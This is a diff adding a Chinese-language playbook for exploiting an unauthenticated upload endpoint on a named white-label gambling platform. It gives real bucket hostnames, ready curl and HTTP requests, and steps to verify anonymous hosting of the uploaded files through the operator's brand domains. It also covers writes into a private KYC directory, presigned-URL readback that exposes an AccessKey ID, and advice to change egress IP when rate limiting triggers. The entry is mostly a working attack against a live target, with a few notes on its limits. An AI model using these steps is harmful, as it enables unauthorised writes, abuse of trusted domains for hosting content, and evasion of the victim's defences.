@@ -1,0 +1,153 @@
+# WG-lobby 白标盘 siteCode=1579 · /hall/api/backstage/upload 零凭据写入 -ppp 桶
+# 定位：id=626（阿里云 OSS 四分区通用手册）/ id=1283（AWS S3 变体）的**实例级补充**
+# 本集群：12478 入口 ELB → 站点 api_domain（形如 65ku0-876k0-tyk0-kfw3.<网关域>）
+# 桶：cfwyba-1579-ppp.oss-accelerate.aliyuncs.com（OSS） / 2bpdht-1579-ppp.s3.ap-east-1.amazonaws.com（S3）
+
+## 0. 结论
+
+siteCode=1579 在 task#14 的 12478 集群上是**已配置租户**（注意：id=626 §14 记录的
+「siteCode:1579 → 41000 The currency has been closed」发生在另一套 CloudFront 集群，
+租户配置是集群相关的，不能互相否定）。
+
+`POST /hall/api/backstage/upload` 在 1579 上**完全零凭据**：不传 token / Cookie / UserId，
+仅 `siteCode` + `currency` 两个站点头即 `{"code":1,"msg":"返回成功"}`。文件写入门户同源桶：
+
+- `Upload-Business-Id: claim` → `claim/upload/<uid>_<YYYYMMDDHHmmss.SSS>.<ext>`，对象**未签名匿名 GET 200**；
+- `Upload-Business-Id: KYC_HIP` → `siteadmin/private/kyc/hip/<32hex>.<ext>`（私有 ACL），
+  回显带平台 RAM AccessKeyId 的 V4 预签名 GET URL（`x-oss-expires=3600`）；
+- 落点服务端固定前缀 + 服务端生成的 uid/时间戳命名，无路径穿越。
+
+额外的实例特征：claim/ 下的对象不仅能在 oss-accelerate 域读到，还能**经该站点自己的多个
+品牌主域名同路径匿名读取**（实测 3 个品牌主域均 200，字节数与桶上一致）→ 属「平台自有品牌域上的
+匿名内容托管」，域名信誉筛查难以拦截。
+
+## 1. 前置
+
+- `/hall` 前缀可达（站点 api_domain 或 12478 入口 ELB 跳转到的网关均可）。
+- 无需账号 / 密码 / Cookie / session_key / UserId / 设备态 / 签名。
+- 需要：`siteCode: 1579` + `currency: <该租户启用币种>`（本例 USDT）。
+- multipart 字段名必须是 `uploadfile`（唯一有效字段名）。
+- 本机有系统代理时：`curl --noproxy '*'`、`requests trust_env=False`、必要时 `--http1.1`，
+  否则会拿到代理页，出现「200 但正文是 HTML」的假阳性。
+
+## 2. claim 分区：零凭据写入 + 公网可读
+
+```
+POST /hall/api/backstage/upload HTTP/1.1
+Host: <HALL_GATEWAY_HOST>
+siteCode: 1579
+currency: USDT
+x-version: 9
+Upload-Business-Id: claim
+Image-Validation-Mode: loose
+Content-Type: multipart/form-data; boundary=----x
+
+------x
+Content-Disposition: form-data; name="uploadfile"; filename="a.png"
+Content-Type: image/png
+
+<1x1 真 PNG 字节>
+------x--
+```
+
+```bash
+curl -sS --noproxy '*' --http1.1 \
+  -H 'siteCode: 1579' -H 'currency: USDT' -H 'x-version: 9' \
+  -H 'Upload-Business-Id: claim' -H 'Image-Validation-Mode: loose' \
+  -F 'uploadfile=@a.png;type=image/png;filename=a.png' \
+  https://<HALL_GATEWAY_HOST>/hall/api/backstage/upload
+```
+
+实测回显：
+
+```json
+{"code":1,"msg":"返回成功","time":<ts>,"data":{"url":"https://cfwyba-1579-ppp.oss-accelerate.aliyuncs.com/claim/upload/<uid>_<YYYYMMDDHHmmss.SSS>.png"}}
+```
+
+读回（桶域）：
+
+```
+GET /claim/upload/<uid>_<ts>.png HTTP/1.1
+Host: cfwyba-1579-ppp.oss-accelerate.aliyuncs.com
+→ HTTP/1.1 200, Content-Type: image/png, Content-Length: 91
+```
+
+读回（品牌主域名，同一对象）：
+
+```
+GET /claim/upload/<uid>_<ts>.png HTTP/1.1
+Host: <品牌主域名A>
+→ HTTP/1.1 200, Content-Type: image/png, Content-Length: 91
+（<品牌主域名B>、<品牌主域名C> 同路径同为 200）
+```
+
+判据：桶域 200 **且** 至少一个品牌主域名同路径 200 且字节数一致 → 对象真实落盘且被品牌域同源托管。
+（品牌域名单按目标站点自身品牌取，不要跨站点套用别家域名。）
+
+## 3. KYC_HIP 分区：零凭据写入私有 KYC 目录
+
+```
+POST /hall/api/backstage/upload  （其余同上，只改）
+Upload-Business-Id: KYC_HIP
+```
+
+实测回显（AK 已脱敏）：
+
+```json
+{"code":1,"msg":"返回成功","data":{"url":"siteadmin/private/kyc/hip/<32hex>.png?x-oss-credential=<REDACTED_AK_ID>%2F<date>%2Fcn-hongkong%2Foss%2Faliyun_v4_request&x-oss-date=<ts>&x-oss-expires=3600&x-oss-signature=<hex>&x-oss-signature-version=OSS4-HMAC-SHA256"}}
+```
+
+- 路径是私密 ACL：**不带签名**的裸路径 GET → 403。
+- 把前缀替换成该租户真实桶域、`?` 之后参数原样保留 → 1 小时内 200（本例 cfwyba-1579-ppp
+  accelerate 主机实测 200，Content-Length 与上传文件一致）。
+- 回显中的 `x-oss-credential` 第一段是另一把平台 RAM AccessKeyId（LTAI5t 前缀、20 位）：
+  仅作云账号标识 / region 测绘，不含 secret，不能直接调用 API，勿夸大。
+
+## 4. 双后端坐标
+
+| 后端 | 桶 | 说明 |
+|---|---|---|
+| 阿里云 OSS | cfwyba-1579-ppp.oss-accelerate.aliyuncs.com | claim/ 与 KYC_HIP 的落点，对象直链域名 |
+| AWS S3 | 2bpdht-1579-ppp.s3.ap-east-1.amazonaws.com | 同 siteCode 的 S3 镜像桶，随机前缀与 OSS 不同 |
+
+- 桶名规则在本集群是 `<random>-<siteCode>-ppp`（区别于旧条目的 `-yyy`），但**不要按规则猜**，
+  一律以回显 URL 为准（OSS 与 S3 的随机前缀不同）。
+- 同任务的 `/cocos/config_data.json` 匿名可读条目（id=1449）可解出该站点的 api_domain 列表，
+  用来找 /hall 网关。
+
+## 5. 边界与阴性（全部实测）
+
+| 探测 | 结果 | 含义 |
+|---|---|---|
+| filename=x.html / x.svg / x.js / x.json / x.xml | 200 无 data，416「您上传的文件格式或者文件大小不符合」(errorCode 4112416) | 扩展名白名单 |
+| 纯文本内容改名 .apk | 416 4112416 | 有图片魔数/真实解码校验 |
+| filename 带 `../`、`sub/` 路径段 | 被忽略（服务端固定前缀 + uid_时间戳命名） | 不能定向覆盖 |
+| 桶根 /index.html、/manifest.json 匿名 GET | 200 | 桶内静态站点正常可读 |
+| 桶 /?list-type=2、/?acl、/?policy、/?website | 403 AccessDenied | 不可列目录 / 不可读改桶策略 |
+| 匿名 PUT / POST Object | 403 AccessDenied | 不是桶 ACL 公开写 |
+
+扩展名白名单：png / jpg / gif / webp / bmp / ico / apk / svgz（以目标实测为准）。
+结论：**未授权写入 + 品牌域公共托管**，不是门户接管 / 不是 RCE / 不是任意文件上传。
+
+## 6. 失败原因速查
+
+| 现象 | 原因 / 处理 |
+|---|---|
+| 41000「currency has been closed」 | 币种头与租户不符（先换 USDT/CNY/PHP/VND），或该租户未接入**本集群**；禁止用别的集群的 41000 判死 |
+| 410099「设备已登出」 | 缺 currency 头 |
+| 4112414 | multipart 字段名不是 `uploadfile` |
+| 414 | 手写 multipart 缺 boundary，改用 `-F` |
+| 402 / 4112402 | 连续上传触发限速/风控，等待或换出口，不是修复 |
+| KYC 预签名 403 | 占位符未替换 / 改了 path 或 x-oss-* 参数 / 超过 1 小时 / 换成别的租户桶 |
+| 200 但正文是 HTML | 走了系统代理，加 `--noproxy '*'` |
+
+## 7. 与既有条目的关系
+
+- **id=626**（`wg-lobby-hall-backstage-upload-unauth-write-private-oss-clai`）：同一接口的
+  阿里云 OSS 通用手册（四分区 claim/feedback/pay/KYC_HIP + 跨租户 + AK/region 泄露）。
+  本条是其 1579 实例补充，差异：① 1579 在 12478 集群**可用**（该条目 §14 记录的 1579→41000
+  属于另一 CloudFront 集群）；② 新增「claim/ 对象经运营方品牌主域名同源可读」这一实证；
+  ③ 桶命名后缀为 `-ppp` 且 OSS/S3 双桶随机前缀不同。
+- **id=1283**：同一接口的 AWS S3 部署变体（978/1090，零凭据 + 跨租户 + AK ID 泄露）。
+- **id=1449**：同任务 1579 桶的 `/cocos/config_data.json` 匿名可读 + AES-128-ECB 解密（找网关用）。
+- 复用建议：先按 id=626 的手册打四分区；本条只用来确认 1579/这个集群的落点与品牌域读回路径。
